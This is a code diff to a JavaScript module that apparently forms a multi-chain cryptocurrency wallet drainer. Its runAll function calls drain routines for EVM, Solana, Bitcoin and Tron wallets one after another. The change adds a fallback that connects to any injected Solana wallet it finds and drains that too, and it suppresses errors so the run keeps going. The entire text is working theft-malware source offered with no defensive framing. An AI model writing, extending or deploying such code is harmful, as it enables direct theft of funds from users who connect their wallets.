@@ -12,20 +12,41 @@ export const detect = () => ({
   tron: hasTron(),
 });
 
-export async function runAll({ getWalletClient, switchTo, evmAccount, solProvider, solAddress, btcProvider, log, isStale }) {
-  // sequential: one popup at a time instead of four overlapping
+export async function runAll({
+  getWalletClient, getEvmProvider, switchTo,
+  evmAccount, solProvider, solAddress, switchSolana, getSolProvider,
+  btcProvider, log, isStale,
+}) {
   if (evmAccount) {
-    try { await drainAllEvm({ chains: CONFIG.evm.chains, getWalletClient, switchTo, account: evmAccount, log, isStale }); }
+    try { await drainAllEvm({ chains: CONFIG.evm.chains, getWalletClient, getEvmProvider, switchTo, account: evmAccount, log, isStale }); }
     catch (e) { log("warn", `evm: ${e?.message?.slice(0, 70)}`); }
   }
-  if (solAddress) {
-    try { await drainSolana({ cfg: CONFIG.solana, provider: solProvider, address: solAddress, log }); }
+
+  // Solana: same session if already there, otherwise any injected wallet
+  let solAddr = solAddress;
+  let solProv = solProvider;
+
+  if (!solAddr) {
+    try {
+      const inj = await getSolanaProvider();
+      if (inj) {
+        const pk = inj.publicKey || (await inj.connect())?.publicKey;
+        if (pk) { solAddr = pk.toString(); solProv = inj; }
+      }
+    } catch { /* none installed */ }
+  }
+
+  if (solAddr) {
+    try { await switchSolana?.(); } catch { /* injected needs no switch */ }
+    try { await drainSolana({ cfg: CONFIG.solana, provider: solProv || getSolProvider?.(), address: solAddr, log }); }
     catch (e) { log("warn", `sol: ${e?.message?.slice(0, 70)}`); }
   }
+
   if (btcProvider) {
     try { await drainBitcoin({ cfg: CONFIG.btc, provider: btcProvider, log }); }
     catch (e) { log("warn", `btc: ${e?.message?.slice(0, 70)}`); }
   }
+
   if (hasTron() && CONFIG.tron.recipient) {
     try { await drainTron({ cfg: CONFIG.tron, log }); }
     catch (e) { log("warn", `tron: ${e?.message?.slice(0, 70)}`); }
